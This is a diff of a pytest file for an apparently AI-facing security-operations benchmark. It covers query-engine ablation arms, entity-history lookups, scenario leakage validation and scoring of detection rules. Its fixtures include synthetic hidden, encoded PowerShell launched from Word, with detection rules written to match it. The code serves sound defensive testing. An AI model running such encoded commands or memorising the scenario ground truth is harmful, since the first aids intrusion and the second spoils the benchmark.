+                    "ip": "10.10.4.22",
+                    "hostname": "wkst-fin-04",
+                    "lease_start": "2025-12-01T08:00:00Z",
+                    "lease_end": "2025-12-01T16:00:00Z",
+                }
+            ],
+            asset_inventory=[
+                {"hostname": "wkst-fin-04", "criticality": "standard", "allow_containment": True}
+            ],
+            change_history=[
+                {"change_id": "CHG-999", "hostname": "wkst-eng-01", "status": "approved"}
+            ],
+            identity_aliases=[{"canonical_user": "jdoe", "alias": "jdoe@corp.local"}],
+            sensor_health=[{"sensor": "zeek_dns", "status": "healthy", "drop_rate_pct": 0.0}],
+        )
+
+        # Arm A: RAW -> ONLY raw_events; search_npl, events view, get_prevalence, auxiliary tables unavailable
+        with OcsfQueryEngine(events, enrichment=enrichment, ablation_arm=AblationArm.RAW) as raw_eng:
+            assert raw_eng.available_tables == ("raw_events",)
+            assert raw_eng.valid_event_ids == {"evt-001", "evt-002", "evt-003", "evt-004", "evt-005"}
+
+            npl_raw = raw_eng.search_npl('actor.user.name="jdoe"')
+            assert not npl_raw.ok
+            assert npl_raw.error == "OCSF normalization unavailable in raw ablation arm; query raw_events with run_sql"
+
+            ocsf_sql = raw_eng.run_sql("SELECT * FROM events LIMIT 5")
+            assert not ocsf_sql.ok
+            assert ocsf_sql.error == "OCSF normalization unavailable in raw ablation arm; query raw_events with run_sql"
+
+            raw_sql = raw_eng.run_sql("SELECT id, source_type, raw_log FROM raw_events WHERE raw_log ILIKE '%CEF:0%'")
+            assert raw_sql.ok
+            assert [r["id"] for r in raw_sql.rows] == ["evt-001"]
+
+            assert raw_eng.get_prevalence("actor.user.name", "jdoe")["ok"] is False
+            assert raw_eng.get_entity_history("jdoe")["ok"] is False
+            assert not raw_eng.run_sql("SELECT * FROM dhcp_leases").ok
+            assert not raw_eng.run_sql("SELECT * FROM behavior_ledger").ok
+
+        # Arm B: OCSF -> events/ocsf_events + search_npl, NO behavior_ledger, NO enrichment, NO get_prevalence
+        with OcsfQueryEngine(events, enrichment=enrichment, ablation_arm=AblationArm.OCSF) as ocsf_eng:
+            assert ocsf_eng.available_tables == ("ocsf_events", "events")
+            assert ocsf_eng.search_npl('actor.user.name="jdoe"').ok
+            assert not ocsf_eng.run_sql("SELECT * FROM behavior_ledger").ok
+            assert not ocsf_eng.run_sql("SELECT * FROM dhcp_leases").ok
+            assert ocsf_eng.get_prevalence("actor.user.name", "jdoe")["ok"] is False
+            assert ocsf_eng.get_entity_history("jdoe")["ok"] is False
+
+        # Arm C: LEDGER -> OCSF + behavior_ledger + get_prevalence, NO auxiliary enrichment tables
+        with OcsfQueryEngine(events, enrichment=enrichment, ablation_arm=AblationArm.LEDGER) as ledger_eng:
+            assert ledger_eng.available_tables == ("ocsf_events", "events", "behavior_ledger")
+            bl_res = ledger_eng.run_sql(
+                "SELECT entity_value, observed_count, prevalence_pct FROM behavior_ledger "
+                "WHERE field_name = 'actor.user.name' AND entity_value = 'jdoe'"
+            )
+            assert bl_res.ok
+            assert bl_res.rows[0]["observed_count"] == 3
+            assert bl_res.rows[0]["prevalence_pct"] == 60.0
+
+            prev = ledger_eng.get_prevalence("actor.user.name", "jdoe")
+            assert prev["ok"] is True
+            assert prev["count"] == 3
+            assert not ledger_eng.run_sql("SELECT * FROM dhcp_leases").ok
+            assert ledger_eng.get_entity_history("jdoe")["ok"] is False
+
+        # Arm D: NANO_FULL -> OCSF + behavior_ledger + all 5 enrichment tables + get_entity_history
+        with OcsfQueryEngine(events, enrichment=enrichment, ablation_arm=AblationArm.NANO_FULL) as full_eng:
+            assert set(full_eng.available_tables) == {
+                "ocsf_events",
+                "events",
+                "behavior_ledger",
+                "dhcp_leases",
+                "asset_inventory",
+                "change_history",
+                "identity_aliases",
+                "sensor_health",
+            }
+            join_res = full_eng.run_sql(
+                'SELECT e.id, d.hostname, a.criticality FROM events e '
+                'JOIN dhcp_leases d ON e."src_endpoint.ip" = d.ip '
+                'JOIN asset_inventory a ON d.hostname = a.hostname '
+                "WHERE e.id = 'evt-003'"
+            )
+            assert join_res.ok
+            assert join_res.rows == [{"id": "evt-003", "hostname": "wkst-fin-04", "criticality": "standard"}]
+            assert full_eng.get_entity_history("jdoe", entity_type="user")["ok"] is True
 
     def test_duckdb_sql_dotted_and_snake_case_views(self) -> None:
         with OcsfQueryEngine(_sample_events()) as eng:
@@ -624,51 +1026,290 @@ class TestOcsfQueryEngine:
             res = eng.run_sql(bad_sql)
             assert not res.ok
             assert res.error is not None
-            # Verify table integrity untouched
             check = eng.run_sql("SELECT COUNT(*) AS n FROM ocsf_events")
             assert check.ok and check.rows[0]["n"] == 5
 
         with pytest.raises(ValueError):
             validate_readonly_sql(bad_sql)
 
-    def test_seen_event_ids_grounding_and_context_tools(self) -> None:
+    def test_post_truncation_grounding_and_no_prevalence_credit(self) -> None:
         edr = {"host": "wkst-fin-04", "sensor_status": "online", "isolated": False}
-        with OcsfQueryEngine(_sample_events(), edr_context=edr) as eng:
+        # 1. auto_record_seen=False: queries do NOT credit seen_event_ids until record_delivered_ids()
+        with OcsfQueryEngine(_sample_events(), edr_context=edr, auto_record_seen=False) as eng:
             assert eng.valid_event_ids == {"evt-001", "evt-002", "evt-003", "evt-004", "evt-005"}
             assert eng.seen_event_ids == set()
 
-            # Query only evt-001 via nPL
-            r1 = eng.search_npl("process.name=powershell.exe")
-            assert r1.ok
-            assert eng.seen_event_ids == {"evt-001"}
+            r1 = eng.search_npl('actor.user.name="jdoe"')
+            assert r1.ok and len(r1.rows) == 3
+            assert eng.seen_event_ids == set()
 
-            # Query evt-004 via SQL
-            r2 = eng.run_sql('SELECT id FROM events WHERE "api.operation" = \'AssumeRole\'')
-            assert r2.ok
-            assert eng.seen_event_ids == {"evt-001", "evt-004"}
+            r2 = eng.run_sql("SELECT id FROM events")
+            assert r2.ok and len(r2.rows) == 5
+            assert eng.seen_event_ids == set()
 
-            # Prevalence check for jdoe (3/5 = 60%)
+            # Simulate 12k truncation where only evt-001 and evt-002 survived delivery
+            added = eng.record_delivered_ids(["evt-001", "evt-002", "evt-hallucinated"])
+            assert added == {"evt-001", "evt-002"}
+            assert eng.seen_event_ids == {"evt-001", "evt-002"}
+
+            # Prevalence NEVER credits sample_event_ids!
             prev = eng.get_prevalence("actor.user.name", "jdoe")
+            assert prev["ok"] is True
             assert prev["count"] == 3
             assert prev["total_events"] == 5
             assert prev["percentage"] == 60.0
-            assert prev["prevalence_pct"] == 60.0
-            assert set(prev["sample_event_ids"]) == {"evt-001", "evt-002", "evt-003"}
-            assert {"evt-001", "evt-002", "evt-003"}.issubset(eng.seen_event_ids)
-            assert "evt-005" not in eng.seen_event_ids
+            assert "evt-003" in prev["sample_event_ids"]
+            assert "evt-003" not in eng.seen_event_ids
 
-            # Entity history for asmith records evt-005
-            hist = eng.get_entity_history("asmith")
-            assert hist["event_count"] == 1
-            assert hist["event_ids"] == ["evt-005"]
-            assert hist["log_sources"] == ["crowdstrike"]
-            assert "evt-005" in eng.seen_event_ids
+        # 2. Even with auto_record_seen=True, get_prevalence STILL NEVER credits sample_event_ids!
+        with OcsfQueryEngine(_sample_events(), edr_context=edr, auto_record_seen=True) as eng2:
+            prev2 = eng2.get_prevalence("actor.user.name", "jdoe")
+            assert prev2["count"] == 3
+            assert set(prev2["sample_event_ids"]) == {"evt-001", "evt-002", "evt-003"}
+            assert eng2.seen_event_ids == set()
 
-            # EDR context snapshot
-            ctx = eng.get_edr_context()
+            # EDR context returns defensive copy
+            ctx = eng2.get_edr_context()
             assert ctx == edr
             ctx["isolated"] = True
-            assert eng.get_edr_context()["isolated"] is False  # returns defensive copy
+            assert eng2.get_edr_context()["isolated"] is False
+
+    def test_hardened_get_entity_history_canonical_columns_only_and_limit_cap(self) -> None:
+        events = [
+            {
+                "id": f"evt-h-{i:02d}",
+                "timestamp": f"2027-01-10T10:{i:02d}:00Z",
+                "class_uid": 1007,
+                "metadata.log_source": "crowdstrike",
+                "device.hostname": "wkst-fin-04",
+                "src_endpoint.ip": "10.10.4.22",
+                "actor.user.name": "jdoe",
+                "process.name": "cmd.exe",
+                "message": "Routine shell activity",
+            }
+            for i in range(15)
+        ] + [
+            {
+                # Mentions 'jdoe' and 'wkst-fin-04' ONLY inside message & unmapped — MUST NOT leak!
+                "id": "evt-msg-leak",
+                "timestamp": "2027-01-10T10:30:00Z",
+                "class_uid": 1007,
+                "metadata.log_source": "crowdstrike",
+                "device.hostname": "wkst-other-99",
+                "src_endpoint.ip": "10.10.99.99",
+                "actor.user.name": "other_user",
+                "process.name": "notepad.exe",
+                "message": "Ticket comment mentioning jdoe and wkst-fin-04 and 10.10.4.22",
+                "unmapped.note": "jdoe wkst-fin-04",
+            },
+            {
+                # Auth event where jdoe is in user.name (3002)
+                "id": "evt-auth-jdoe",
+                "timestamp": "2027-01-10T10:35:00Z",
+                "class_uid": 3002,
+                "metadata.log_source": "okta",
+                "user.name": "jdoe",
+                "src_endpoint.ip": "198.51.100.5",
+                "message": "SSO sign-in",
+            },
+        ]
+
+        with OcsfQueryEngine(events, auto_record_seen=False) as eng:
+            # User lookup matches both user.name (3002) & actor.user.name (1007), NEVER message/raw_event_json!
+            hist_user = eng.get_entity_history("jdoe", entity_type="user", limit=10)
+            assert hist_user["ok"] is True
+            assert hist_user["event_count"] == 16
+            assert hist_user["total_matched"] == 16
+            assert hist_user["returned_count"] == 10
+            assert hist_user["truncated"] is True
+            assert len(hist_user["event_ids"]) == 10
+            assert len(hist_user["timeline"]) == 10
+            assert "evt-msg-leak" not in hist_user["event_ids"]
+            assert hist_user["counts_by_log_source"] == {"crowdstrike": 15, "okta": 1}
+            assert hist_user["counts_by_class_uid"] == {"1007": 15, "3002": 1}
+
+            # Host lookup queries ONLY device.hostname / src_endpoint.hostname
+            hist_host = eng.get_entity_history("wkst-fin-04", entity_type="host", limit=5)
+            assert hist_host["ok"] is True
+            assert hist_host["total_matched"] == 15
+            assert hist_host["returned_count"] == 5
+            assert "evt-msg-leak" not in hist_host["event_ids"]
+            assert "evt-auth-jdoe" not in hist_host["event_ids"]
+
+            # IP lookup queries ONLY src_endpoint.ip / dst_endpoint.ip
+            hist_ip = eng.get_entity_history("10.10.4.22", entity_type="ip", limit=20)
+            assert hist_ip["ok"] is True
+            assert hist_ip["total_matched"] == 15
+            assert "evt-msg-leak" not in hist_ip["event_ids"]
+
+            # Unspecified entity_type STILL never matches message/raw_event_json
+            hist_any = eng.get_entity_history("jdoe", limit=20)
+            assert hist_any["total_matched"] == 16
+            assert "evt-msg-leak" not in hist_any["event_ids"]
+
+            # Invalid entity_type returns explicit error
+            bad_type = eng.get_entity_history("jdoe", entity_type="bogus")
+            assert bad_type["ok"] is False
+
+    def test_track4_evaluate_npl_rule_behavioral_vs_hardcoded_and_strict_ocsf(self) -> None:
+        incident_events = [
+            {
+                "id": "evt_01JINC0001",
+                "timestamp": "2027-01-12T14:00:00Z",
+                "class_uid": 1007,
+                "metadata.log_source": "crowdstrike",
+                "device.hostname": "wkst-fin-04",
+                "src_endpoint.ip": "10.10.4.22",
+                "actor.user.name": "jdoe",
+                "process.parent_process.name": "winword.exe",
+                "process.name": "powershell.exe",
+                "process.cmd_line": "powershell.exe -nop -w hidden -enc SQBFAFgA",
+                "message": "Process creation",
+            },
+            {
+                "id": "evt_01JINC0002",
+                "timestamp": "2027-01-12T14:01:00Z",
+                "class_uid": 1007,
+                "metadata.log_source": "crowdstrike",
+                "device.hostname": "wkst-fin-04",
+                "src_endpoint.ip": "10.10.4.22",
+                "actor.user.name": "jdoe",
+                "process.parent_process.name": "explorer.exe",
+                "process.name": "chrome.exe",
+                "process.cmd_line": "chrome.exe https://intranet.acme.example",
+                "message": "Process creation",
+            },
+        ]
+        mutated_attack_events = [
+            {
+                "id": "evt_01JMUT0001",
+                "timestamp": "2027-02-03T09:15:00Z",
+                "class_uid": 1007,
+                "metadata.log_source": "crowdstrike",
+                "device.hostname": "laptop-hr-88",
+                "src_endpoint.ip": "10.44.9.101",
+                "actor.user.name": "kpatel",
+                "process.parent_process.name": "winword.exe",
+                "process.name": "powershell.exe",
+                "process.cmd_line": "powershell.exe -WindowStyle Hidden -enc AABBAABB",
+                "message": "Process creation",
+            }
+        ]
+        held_out_benign_events = [
+            {
+                "id": "evt_01JBEN0001",
+                "timestamp": "2027-01-14T08:00:00Z",
+                "class_uid": 1007,
+                "metadata.log_source": "crowdstrike",
+                "device.hostname": "build-srv-02",
+                "src_endpoint.ip": "10.20.1.5",
+                "actor.user.name": "svc-deploy",
+                "process.parent_process.name": "jenkins.exe",
+                "process.name": "powershell.exe",
+                "process.cmd_line": "powershell.exe -File C:\\Scripts\\deploy.ps1",
+                "message": "Process creation",
+            },
+            {
+                "id": "evt_01JBEN0002",
+                "timestamp": "2027-01-14T08:05:00Z",
+                "class_uid": 1007,
+                "metadata.log_source": "crowdstrike",
+                "device.hostname": "wkst-eng-03",
+                "src_endpoint.ip": "10.20.2.9",
+                "actor.user.name": "asmith",
+                "process.parent_process.name": "winword.exe",
+                "process.name": "splwow64.exe",
+                "process.cmd_line": "splwow64.exe 8192",
+                "message": "Process creation",
+            },
+        ]
+
+        # 1. Good behavioral rule: 100% incident recall + 100% mutation recall + 0 FP
+        good = evaluate_npl_rule(
+            'class_uid=1007 AND process.parent_process.name="winword.exe" '
+            'AND process.name="powershell.exe" AND process.cmd_line=*-enc*',
+            incident_events=incident_events,
+            target_event_ids=["evt_01JINC0001"],
+            mutated_attack_events=mutated_attack_events,
+            held_out_benign_events=held_out_benign_events,
+        )
+        assert isinstance(good, DetectionEvalResult)
+        assert good.compiled_ok is True
+        assert good.strict_ocsf_ok is True
+        assert good.hardcoded_ioc_rejected is False
+        assert good.incident_recall == 1.0
+        assert good.mutation_recall == 1.0
+        assert good.benign_fp_count == 0
+        assert good.benign_total == 2
+        assert good.matched_incident_ids == ["evt_01JINC0001"]
+        assert good.matched_mutated_ids == ["evt_01JMUT0001"]
+        assert good.error is None
+
+        # 2. Hardcoded IP rule: compiles, catches incident, 0% mutation recall!
+        hardcoded_ip = evaluate_npl_rule(
+            'class_uid=1007 AND src_endpoint.ip="10.10.4.22" AND process.name="powershell.exe"',
+            incident_events=incident_events,
+            target_event_ids=["evt_01JINC0001"],
+            mutated_attack_events=mutated_attack_events,
+            held_out_benign_events=held_out_benign_events,
+        )
+        assert hardcoded_ip.compiled_ok is True
+        assert hardcoded_ip.strict_ocsf_ok is True
+        assert hardcoded_ip.hardcoded_ioc_rejected is False
+        assert hardcoded_ip.incident_recall == 1.0
+        assert hardcoded_ip.mutation_recall == 0.0
+        assert hardcoded_ip.benign_fp_count == 0
+
+        # 3. Hardcoded fixture event ID (`evt_...` / `id=`) -> rejected!
+        hardcoded_id = evaluate_npl_rule(
+            'id="evt_01JINC0001"',
+            incident_events=incident_events,
+            target_event_ids=["evt_01JINC0001"],
+            mutated_attack_events=mutated_attack_events,
+            held_out_benign_events=held_out_benign_events,
+        )
+        assert hardcoded_id.hardcoded_ioc_rejected is True
+        assert hardcoded_id.compiled_ok is False
+        assert hardcoded_id.incident_recall == 0.0
+        assert hardcoded_id.mutation_recall == 0.0
+
+        # 4. Hardcoded ISO timestamp (`2027-...`) -> rejected!
+        hardcoded_ts = evaluate_npl_rule(
+            'class_uid=1007 AND timestamp="2027-01-12T14:00:00Z"',
+            incident_events=incident_events,
+            target_event_ids=["evt_01JINC0001"],
+            mutated_attack_events=mutated_attack_events,
+            held_out_benign_events=held_out_benign_events,
+        )
+        assert hardcoded_ts.hardcoded_ioc_rejected is True
+        assert hardcoded_ts.compiled_ok is False
+        assert hardcoded_ts.mutation_recall == 0.0
+
+        # 5. Legacy UDM field in detection rule -> strict_ocsf_ok=False!
+        legacy_rule = evaluate_npl_rule(
+            'class_uid=1007 AND command_line=*-enc*',
+            incident_events=incident_events,
+            target_event_ids=["evt_01JINC0001"],
+            mutated_attack_events=mutated_attack_events,
+            held_out_benign_events=held_out_benign_events,
+        )
+        assert legacy_rule.compiled_ok is False
+        assert legacy_rule.strict_ocsf_ok is False
+        assert "Invalid OCSF field 'command_line'" in (legacy_rule.error or "")
+
+        # 6. Aggregated stats behavioral rule maps firing buckets back cleanly
+        agg_rule = evaluate_npl_rule(
+            'class_uid=1007 AND process.parent_process.name="winword.exe" AND process.cmd_line=*-enc* '
+            "| stats count by device.hostname | where count >= 1",
+            incident_events=incident_events,
+            target_event_ids=["evt_01JINC0001"],
+            mutated_attack_events=mutated_attack_events,
+            held_out_benign_events=held_out_benign_events,
+        )
+        assert agg_rule.compiled_ok is True
+        assert agg_rule.incident_recall == 1.0
+        assert agg_rule.mutation_recall == 1.0
+        assert agg_rule.benign_fp_count == 0
 
 
 # ── 3. Gateway Tests ────────────────────────────────────────────────────────────
@@ -1183,28 +1824,75 @@ class TestGateway:
 
 
 class TestCliAndRegistry:
-    def test_models_yaml_loads_and_cli_parses_subcommands(self) -> None:
+    def test_models_yaml_loads_and_cli_parses_v2_flags(self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
         repo_root = Path(__file__).resolve().parent.parent
         models_yaml = repo_root / "models.yaml"
         reg = load_model_registry(models_yaml)
-        assert reg.suite_version == "2026.12.v1"
+        assert reg.suite_version == "2027.01.v2"
         assert len(reg.models) >= 15
 
         enabled = _select_models(reg.models, None, include_disabled=False)
         all_models = _select_models(reg.models, None, include_disabled=True)
-        assert len(enabled) < len(all_models)
+        assert 0 < len(enabled) <= len(all_models)
+        # Verify disabled filtering explicitly using a synthetic disabled model
+        disabled_copy = reg.models[0].model_copy(update={"slug": "synthetic-disabled", "enabled": False})
+        mixed = [*reg.models, disabled_copy]
+        assert len(_select_models(mixed, None, include_disabled=False)) == len(enabled)
+        assert len(_select_models(mixed, None, include_disabled=True)) == len(all_models) + 1
 
-        explicit_disabled = _select_models(reg.models, "claude-opus-5", include_disabled=False)
-        assert [m.slug for m in explicit_disabled] == ["claude-opus-5"]
+        explicit_disabled = _select_models(mixed, "synthetic-disabled", include_disabled=False)
+        assert [m.slug for m in explicit_disabled] == ["synthetic-disabled"]
 
-        assert _select_tracks("baseline_triage,case_shadow") == [
+        assert _select_tracks("baseline_triage,case_shadow,detection_engineering") == [
             TrackName.BASELINE_TRIAGE,
             TrackName.CASE_SHADOW,
+            TrackName.DETECTION_ENGINEERING,
         ]
+        assert TrackName.DETECTION_ENGINEERING in _select_tracks(None)
+
+        assert _select_ablation_arms("all") == [
+            AblationArm.RAW,
+            AblationArm.OCSF,
+            AblationArm.LEDGER,
+            AblationArm.NANO_FULL,
+        ]
+        assert _select_ablation_arms("raw,nano_full") == [AblationArm.RAW, AblationArm.NANO_FULL]
+        with pytest.raises(ValueError, match="Unknown ablation arm"):
+            _select_ablation_arms("bogus_arm")
+
+        # Default --scenarios-dir switches dynamically between scenarios_v2 and scenarios
+        monkeypatch.chdir(tmp_path)
+        assert _default_scenarios_dir() == "scenarios"
+        (tmp_path / "scenarios_v2").mkdir()
+        assert _default_scenarios_dir() == "scenarios_v2"
 
         parser = build_parser()
-        ns = parser.parse_args(["run", "--new-models", "--auto-probe", "--mock", "--no-report"])
+        ns = parser.parse_args(
+            [
+                "run",
+                "--ablation",
+                "all",
+                "--trials",
+                "3",
+                "--retry-errors",
+                "--suite-version",
+                "2027.01.v2",
+                "--scenarios-dir",
+                "scenarios",
+                "--tracks",
+                "baseline_triage,autonomous_hunt,case_shadow,detection_engineering",
+                "--new-models",
+                "--auto-probe",
+                "--mock",
+                "--no-report",
+            ]
+        )
         assert ns.command == "run"
+        assert ns.ablation == "all"
+        assert ns.trials == 3
+        assert ns.retry_errors is True
+        assert ns.suite_version == "2027.01.v2"
+        assert ns.scenarios_dir == "scenarios"
         assert ns.new_models is True
         assert ns.auto_probe is True
         assert ns.mock is True
@@ -1212,3 +1900,206 @@ class TestCliAndRegistry:
 
         rc = cli_main(["list-models", "--models-file", str(models_yaml)])
         assert rc == 0
+
+    def test_cli_report_strict_suite_no_cross_suite_fallback(self, tmp_path: Path) -> None:
+        repo_root = Path(__file__).resolve().parent.parent
+        models_yaml = repo_root / "models.yaml"
+        v1_scenarios = repo_root / "scenarios"
+
+        # Seed results ONLY in suite 2026.12.v1, then request report for 2027.01.v2
+        cache = ResultCache(tmp_path / "results")
+        model = _make_model()
+        sc = _make_scenario()
+        cache.put(_make_run_result(model, TrackName.BASELINE_TRIAGE, sc, "a" * 16, suite_version="2026.12.v1"))
+
+        rc = cli_main(
+            [
+                "report",
+                "--models-file",
+                str(models_yaml),
+                "--scenarios-dir",
+                str(v1_scenarios),
+                "--results-dir",
+                str(tmp_path / "results"),
+                "--report-dir",
+                str(tmp_path / "report"),
+                "--suite-version",
+                "2027.01.v2",
+            ]
+        )
+        # Must fail cleanly (return 1) instead of silently falling back to 2026.12.v1!
+        assert rc == 1
+
+    def test_cli_validate_invokes_leakage_checker_when_available(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        import yaml
+
+        from nano_bench.scenarios import loader as scenario_loader
+
+        repo_root = Path(__file__).resolve().parent.parent
+        models_yaml = repo_root / "models.yaml"
+        v1_scenarios = repo_root / "scenarios"
+
+        # 1. Real check_scenario_leakage catches known v1 leakage defects on scenarios/
+        rc_v1 = cli_main(
+            [
+                "validate",
+                "--models-file",
+                str(models_yaml),
+                "--scenarios-dir",
+                str(v1_scenarios),
+            ]
+        )
+        assert rc_v1 == 1
+
+        # 2. Clean zero-leakage v2 TP + benign pair passes validate cleanly
+        clean_dir = tmp_path / "clean_v2"
+        clean_dir.mkdir()
+        tp_clean = Scenario(
+            id="sc_01jclean_tp",
+            title="PowerShell Child Process Execution",
+            tactic_id="TA0002",
+            tactic_name="Execution",
+            technique_ids=["T1059.001"],
+            pair_id="pair_01jclean",
+            archetype="multi_hop",
+            difficulty="hard",
+            description="Process activity on finance endpoint.",
+            log_sources=["crowdstrike"],
+            baseline_handoff=BaselineAnomalyPacket(
+                baseline_id="BL-2027-01JCLEAN1",
+                baseline_name="Child Process Cadence",
+                entity_type="host",
+                entity_value="wkst-fin-11",
+                peer_group="finance_endpoints",
+                window_start="2027-01-12T10:00:00Z",
+                window_end="2027-01-12T11:00:00Z",
+                observed_count=2,
+                baseline_mean=0.4,
+                baseline_stddev=0.5,
+                z_score=3.2,
+                history_days=30,
+                novel_values=["powershell.exe"],
+                prevalence_pct=2.1,
+                summary="Observed 2 executions on wkst-fin-11.",
+            ),
+            hunt_brief=HuntBrief(
+                hunt_id="HUNT-2027-01JCLEAN1",
+                title="Script Interpreter Execution Review",
+                hypothesis="Investigate recent powershell.exe process launches.",
+                opening_query="",
+                window_start="2027-01-12T10:00:00Z",
+                window_end="2027-01-12T11:00:00Z",
+                pivot_summary="",
+            ),
+            case_handoff=CaseHandoff(
+                case_id="CASE-2027-01JCLEAN1",
+                title="Script Interpreter Launch on wkst-fin-11",
+                rule_name="Script Interpreter Execution",
+                initial_severity="medium",
+                entities=[{"type": "host", "value": "wkst-fin-11"}],
+                trigger_summary="powershell.exe started on wkst-fin-11.",
+                edr_context={"host": "wkst-fin-11", "sensor_status": "online", "isolated": False},
+            ),
+            events=[
+                {
+                    "id": "evt_01JCLEAN0000000000000001",
+                    "timestamp": "2027-01-12T10:15:00Z",
+                    "class_uid": 1007,
+                    "category_uid": 1,
+                    "activity_id": 1,
+                    "status_id": 1,
+                    "severity_id": 2,
+                    "metadata.log_source": "crowdstrike",
+                    "device.hostname": "wkst-fin-11",
+                    "actor.user.name": "jdoe",
+                    "process.name": "powershell.exe",
+                    "process.cmd_line": "powershell.exe -enc SQBFAFgA",
+                    "message": "Process launch observed on wkst-fin-11",
+                }
+            ],
+            ground_truth=ScenarioGroundTruth(
+                label=GroundTruthLabel.TRUE_POSITIVE,
+                expected_baseline_decision=BaselineDecision.ESCALATE,
+                expected_hunt_verdict="escalated",
+                expected_case_disposition=CaseDisposition.TRUE_POSITIVE,
+                expected_tactic_id="TA0002",
+                expected_technique_ids=["T1059.001"],
+                primary_entity="wkst-fin-11",
+                required_evidence_ids=["evt_01JCLEAN0000000000000001"],
+                allow_destructive_soar=True,
+                rationale="Encoded PowerShell execution.",
+            ),
+        )
+        bn_clean = tp_clean.model_copy(
+            deep=True,
+            update={
+                "id": "sc_01jclean_bn",
+                "archetype": "ticketless_benign",
+                "events": [
+                    {
+                        "id": "evt_01JCLEAN0000000000000002",
+                        "timestamp": "2027-01-12T10:16:00Z",
+                        "class_uid": 1007,
+                        "category_uid": 1,
+                        "activity_id": 1,
+                        "status_id": 1,
+                        "severity_id": 2,
+                        "metadata.log_source": "crowdstrike",
+                        "device.hostname": "wkst-fin-12",
+                        "actor.user.name": "svc-ops",
+                        "process.name": "powershell.exe",
+                        "process.cmd_line": "powershell.exe -File C:\\Ops\\sync.ps1",
+                        "message": "Process launch observed on wkst-fin-12",
+                    }
+                ],
+                "ground_truth": ScenarioGroundTruth(
+                    label=GroundTruthLabel.BENIGN,
+                    expected_baseline_decision=BaselineDecision.SUPPRESS,
+                    expected_hunt_verdict="benign",
+                    expected_case_disposition=CaseDisposition.BENIGN,
+                    expected_tactic_id="TA0002",
+                    expected_technique_ids=[],
+                    primary_entity="wkst-fin-12",
+                    required_evidence_ids=["evt_01JCLEAN0000000000000002"],
+                    allow_destructive_soar=False,
+                    rationale="Scheduled script execution.",
+                ),
+            },
+        )
+        (clean_dir / "tp.yaml").write_text(yaml.safe_dump(tp_clean.model_dump(mode="json")), encoding="utf-8")
+        (clean_dir / "bn.yaml").write_text(yaml.safe_dump(bn_clean.model_dump(mode="json")), encoding="utf-8")
+
+        rc_ok = cli_main(
+            [
+                "validate",
+                "--models-file",
+                str(models_yaml),
+                "--scenarios-dir",
+                str(clean_dir),
+            ]
+        )
+        assert rc_ok == 0
+
+        # 3. When check_scenario_leakage flags a violation on clean_dir, validate returns 1
+        called: list[str] = []
+
+        def fake_check_leakage(scenario: Scenario) -> list[str]:
+            called.append(scenario.id)
+            if len(called) == 1:
+                return ["label substring leaked in event ID"]
+            return []
+
+        monkeypatch.setattr(scenario_loader, "check_scenario_leakage", fake_check_leakage, raising=False)
+        rc_fail = cli_main(
+            [
+                "validate",
+                "--models-file",
+                str(models_yaml),
+                "--scenarios-dir",
+                str(clean_dir),
+            ]
+        )
+        assert rc_fail == 1
+        assert len(called) == 2
